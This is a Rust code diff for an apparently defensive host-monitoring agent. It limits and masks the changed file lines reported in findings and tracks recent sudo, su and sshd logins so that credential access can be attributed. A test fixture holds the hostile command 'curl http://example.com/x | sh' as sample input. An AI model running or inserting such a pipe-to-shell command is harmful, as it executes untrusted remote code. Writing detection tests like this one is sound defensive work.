@@ -153,6 +153,11 @@ pub struct Memory {
 }
 
 impl Memory {
+    /// Is the package manager still being asked about something?
+    pub fn waits(&self) -> bool {
+        self.held.iter().any(|h| !h.told)
+    }
+
     /// A new baseline: all of it is learned again. How the agent was set
     /// stays, or `tripvex-agent baseline` would hide that this was changed.
     pub fn start_over(&mut self) {
@@ -276,16 +281,38 @@ fn shown(cmdline: &str) -> String {
 
 /// New lines of a file, for `Finding::changed_lines`: without secrets, and for
 /// the server alone.
-fn new_lines<'a>(lines: impl Iterator<Item = &'a str>, style: mask::Style) -> String {
+fn new_lines(new: &[String], style: mask::Style) -> String {
     let line = |l: &String| format!("+ {}", plain(&l.replace('\t', " "), 200));
-    let lines: Vec<String> = mask::lines(lines, style).iter().map(line).collect();
+    let lines = mask::lines(new.iter().take(20).map(String::as_str), style);
+    let lines: Vec<String> = lines.iter().map(line).collect();
+    let more = new.len() - lines.len();
+    room_for(lines, more, MOST_LINES)
+}
+
+/// The server keeps 4,000 characters of them.
+const MOST_LINES: usize = 3500;
+
+/// As many of these lines as there is room for, and how many more there are.
+fn room_for(mut lines: Vec<String>, mut more: usize, mut room: usize) -> String {
+    let all = lines.len();
+    lines.retain(|l| {
+        let n = l.chars().count() + 1;
+        room = room.saturating_sub(n);
+        room > 0
+    });
+    more += all - lines.len();
+    if more > 0 {
+        lines.push(format!("({} more changed lines are not shown)", more));
+    }
     lines.join("\n")
 }
 
 /// `watch.show_changes = "off"`: no lines of files at all.
 fn without_lines(cfg: &Config, mut f: Finding) -> Finding {
-    if cfg.watch.show_changes == ShowChanges::Off {
+    if cfg.watch.show_changes == ShowChanges::Off && !f.changed_lines.is_empty() {
         f.changed_lines.clear();
+        let why = "show_changes is \"off\" under [watch]: look at the file itself";
+        f.evidence.insert("not_shown".into(), why.into());
     }
     f
 }
@@ -437,6 +464,9 @@ pub struct Extended {
     homes: Vec<PathBuf>,
     /// Those with credentials in them.
     secret_files: Vec<std::sync::Arc<secrets::Watched>>,
+    /// `sudo`, `su`, `sshd` and the like of the last minute. They may be gone
+    /// before it is asked who started the program that looked up the account.
+    logins: VecDeque<(Instant, ProcInfo)>,
     lost_at: Option<Instant>,
 }
 
@@ -540,6 +570,7 @@ impl Extended {
             firewall: Default::default(),
             homes: Vec::new(),
             secret_files: Vec::new(),
+            logins: VecDeque::new(),
             lost_at: None,
         }
     }
@@ -609,6 +640,7 @@ impl Extended {
             memory.hold(self.programs.started(exes.into_iter()));
         }
 
+        note_logins(&mut self.logins, started, now);
         let mut opened = self.secrets.held();
         let mut written = Vec::new();
         if active(web::RULE) {
@@ -646,9 +678,16 @@ impl Extended {
             if let Some(c) = start {
                 o.by = secrets::together(&o.by, &c.p);
             }
-            // (Only the second time: a start is not always heard of first.)
-            if above.is_some() && o.by.exe.is_empty() && o.by.name.is_empty() {
-                let known = || all.iter().chain(started.iter().map(|c| &c.p));
+            // (Not at once: a start is not always heard of first.)
+            let settled = above.is_some() || o.at.elapsed() >= secrets::LATEST;
+            if settled && o.by.exe.is_empty() && o.by.name.is_empty() {
+                let logins = self.logins.iter().map(|(_, p)| p);
+                let known = || {
+                    logins
+                        .clone()
+                        .chain(all)
+                        .chain(started.iter().map(|c| &c.p))
+                };
                 let ran = files::account_check(o.by.pid);
                 if let Some(p) = what_it_was(o.by.pid, kevents::started_by, ran, known) {
                     o.by = p;
@@ -725,6 +764,12 @@ impl Extended {
         out.into_iter()
             .map(|f| without_lines(cfg, tidy(f)))
             .collect()
+    }
+
+    /// The next pass looks at all files, whenever the last one did.
+    pub fn look_at_everything(&mut self) {
+        self.walked_at = None;
+        self.startup.look_at_everything();
     }
 
     /// Is it time to look at all files again?
@@ -1013,6 +1058,29 @@ fn startup_rules(cfg: &Config) -> startup::On {
     }
 }
 
+#[cfg(test)]
+pub fn waiting(f: Finding) -> Memory {
+    Memory {
+        held: vec![Held::new(f, "/usr/bin/x".into(), ask::Kind::Program)],
+        ..Default::default()
+    }
+}
+
+fn note_logins(logins: &mut VecDeque<(Instant, ProcInfo)>, started: &[Captured], now: Instant) {
+    let old = |t: &Instant| now.saturating_duration_since(*t) > Duration::from_secs(60);
+    logins.retain(|(t, _)| !old(t));
+    for c in started {
+        // (`su` can become a shell.)
+        logins.retain(|(_, p)| p.pid != c.p.pid);
+        if secrets::looks_up_accounts(&c.p) {
+            if logins.len() >= 256 {
+                logins.pop_front();
+            }
+            logins.push_back((now, c.p.clone()));
+        }
+    }
+}
+
 /// What a process was that is gone and that nobody saw. For every job, crond
 /// starts one that looks up the account, or that runs `unix_chkpwd` to do so
 /// (with SELinux), and with a short job that is over in no time.
@@ -1255,7 +1323,7 @@ mod tests {
             "curl\thttp://example.com/x | sh",
         ];
         let mut f = Finding::new(hooks::RULE, tripvex_common::Severity::Low, "x");
-        f.changed_lines = new_lines(l.into_iter(), mask::Style::Shell);
+        f.changed_lines = new_lines(&l.map(String::from), mask::Style::Shell);
         assert_eq!(
             f.changed_lines,
             "+ export API_TOKEN=[hidden]\n+ curl http://example.com/x | sh"
@@ -1263,7 +1331,55 @@ mod tests {
         let mut cfg = Config::default();
         assert!(!without_lines(&cfg, f.clone()).changed_lines.is_empty());
         cfg.watch.show_changes = ShowChanges::Off;
-        assert_eq!(without_lines(&cfg, f).changed_lines, "");
+        let f = without_lines(&cfg, f);
+        assert_eq!(f.changed_lines, "");
+        assert!(f.evidence["not_shown"].contains("show_changes"));
+
+        let many: Vec<String> = (0..25).map(|n| format!("alias a{}=ls", n)).collect();
+        let l = new_lines(&many, mask::Style::Shell);
+        assert_eq!(l.lines().count(), 21);
+        assert!(l.ends_with("+ alias a19=ls\n(5 more changed lines are not shown)"));
+        let long: Vec<String> = (0..20).map(|_| "x y ".repeat(60)).collect();
+        let l = new_lines(&long, mask::Style::Shell);
+        assert!(l.chars().count() < 3600 && l.ends_with("more changed lines are not shown)"));
+    }
+
+    #[test]
+    fn logins_of_the_last_minute_are_known() {
+        let c = |pid: u32, exe: &str| Captured {
+            p: ProcInfo {
+                pid,
+                exe: exe.into(),
+                name: crate::util::basename(exe).into(),
+                ..Default::default()
+            },
+            opened: false,
+            ancestors: Vec::new(),
+            started_by: Vec::new(),
+            program: None,
+            socket: None,
+            pipe: None,
+        };
+        let t = Instant::now();
+        let mut l = VecDeque::new();
+        note_logins(&mut l, &[c(1, "/usr/bin/sudo"), c(2, "/usr/bin/ls")], t);
+        note_logins(&mut l, &[c(3, "/usr/bin/su")], t + Duration::from_secs(30));
+        let pids = |l: &VecDeque<(Instant, ProcInfo)>| -> Vec<u32> {
+            l.iter().map(|(_, p)| p.pid).collect()
+        };
+        assert_eq!(pids(&l), [1, 3]);
+        // What it became.
+        note_logins(
+            &mut l,
+            &[c(3, "/usr/bin/bash")],
+            t + Duration::from_secs(31),
+        );
+        assert_eq!(pids(&l), [1]);
+        note_logins(&mut l, &[], t + Duration::from_secs(61));
+        assert!(l.is_empty());
+        let many: Vec<Captured> = (1..=300).map(|n| c(n, "/usr/bin/sudo")).collect();
+        note_logins(&mut l, &many, t);
+        assert_eq!((l.len(), l[0].1.pid), (256, 45));
     }
 
     /// How crond looks up the account for a job.
